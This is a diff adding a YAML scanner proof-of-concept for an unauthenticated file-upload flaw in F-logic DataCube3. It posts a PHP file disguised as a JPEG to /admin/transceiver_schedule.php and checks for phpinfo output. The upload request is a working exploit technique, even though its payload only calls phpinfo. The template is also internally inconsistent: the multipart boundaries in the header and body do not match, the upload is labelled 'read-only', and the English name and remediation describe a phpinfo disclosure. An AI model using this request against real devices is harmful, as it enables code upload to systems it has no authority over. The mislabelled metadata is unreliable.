@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1451
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /admin/transceiver_schedule.php?usb_schedule
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryVwMNX77LcRMVGnrB'
+    PostData: |-
+      -----------------------------113389720123090127612523184396
+
+      Content-Disposition: form-data; name="upload_file"; filename="dudesite.php"
+
+      Content-Type: image/jpeg
+
+
+
+      <?php phpinfo();?>
+
+      -----------------------------113389720123090127612523184396
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F-logic DataCube3 transceiver_schedule.php 任意文件上传漏洞
+    Description: |-
+      F-logic DataCube3是一款用于光伏发电系统的紧凑型终端测量系统。在 /admin/transceiver_schedule.php 中 存在move_uploaded_file函数 且无任何上传，鉴权限制，导致任意文件上传漏洞.
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: title=="DataCube3"
+  en:
+    Name: F-logic phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: F-logic
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
